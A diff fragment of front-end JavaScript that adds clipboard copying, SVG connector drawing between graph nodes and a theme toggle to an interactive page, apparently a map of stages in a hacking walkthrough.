+function scrollToNode(id){const el=document.querySelector('.node[data-id="'+id+'"]');
+  if(el&&window.matchMedia('(max-width:959px)').matches){el.scrollIntoView({behavior:'smooth',block:'center'});}}
+function copy(text,btn){
+  const ok=()=>{btn.textContent='✓';btn.classList.add('done');setTimeout(()=>{btn.textContent='⧉';btn.classList.remove('done');},1100);};
+  try{navigator.clipboard.writeText(text).then(ok,()=>fallback(text,ok));}catch(e){fallback(text,ok);}
+}
+function fallback(text,ok){try{const ta=document.createElement('textarea');ta.value=text;ta.style.position='fixed';ta.style.opacity='0';document.body.appendChild(ta);ta.select();document.execCommand('copy');document.body.removeChild(ta);ok();}catch(e){}}
+const svg=document.getElementById('wires');
+function drawWires(){
+  const host=svg.parentElement, hb=host.getBoundingClientRect();
+  svg.setAttribute('viewBox','0 0 '+hb.width+' '+hb.height);
+  while(svg.firstChild) svg.removeChild(svg.firstChild);
+  if(window.matchMedia('(max-width:720px)').matches) return;
+  const center=(el,edge)=>{const r=el.getBoundingClientRect();return {x:r.left-hb.left+r.width/2, y:edge==='b'?r.bottom-hb.top:r.top-hb.top};};
+  EDGES.forEach(([a,b])=>{
+    const ea=document.querySelector('.node[data-id="'+a+'"]'), eb=document.querySelector('.node[data-id="'+b+'"]');
+    if(!ea||!eb) return;
+    const p1=center(ea,'b'), p2=center(eb,'t');
+    const active=(current===a||current===b);
+    const path=document.createElementNS('http://www.w3.org/2000/svg','path');
+    const my=(p1.y+p2.y)/2;
+    path.setAttribute('d',`M${p1.x},${p1.y} C${p1.x},${my} ${p2.x},${my} ${p2.x},${p2.y}`);
+    path.setAttribute('fill','none');
+    path.setAttribute('stroke',active?accentOf(current):cssVar('--line'));
+    path.setAttribute('stroke-width',active?'2.2':'1.3');
+    path.setAttribute('opacity',active?'0.95':'0.5');
+    svg.appendChild(path);
+  });
+}
+function cssVar(v){return getComputedStyle(document.body).getPropertyValue(v).trim()||'#888';}
+function accentOf(id){const map={recon:'--crown',svc:'--link',foot:'--violet',root:'--danger',hold:'--ok'};return cssVar(map[N[id].cat]);}
+const root=document.documentElement, tbtn=document.getElementById('theme');
+function sysDark(){return window.matchMedia('(prefers-color-scheme:dark)').matches;}
+let stored=null; try{stored=localStorage.getItem('kothw-theme');}catch(e){}
+if(stored){root.setAttribute('data-theme',stored);}
+tbtn.addEventListener('click',()=>{
+  const cur=root.getAttribute('data-theme')||(sysDark()?'dark':'light');
+  const next=cur==='dark'?'light':'dark';
+  root.setAttribute('data-theme',next);
+  try{localStorage.setItem('kothw-theme',next);}catch(e){}
+  drawWires();
+});
+let rt;
+window.addEventListener('resize',()=>{clearTimeout(rt);rt=setTimeout(drawWires,120);});
+if(document.fonts&&document.fonts.ready){document.fonts.ready.then(drawWires);}
+window.addEventListener('load',drawWires);
+select('entry');
+setTimeout(drawWires,60);
+</script>
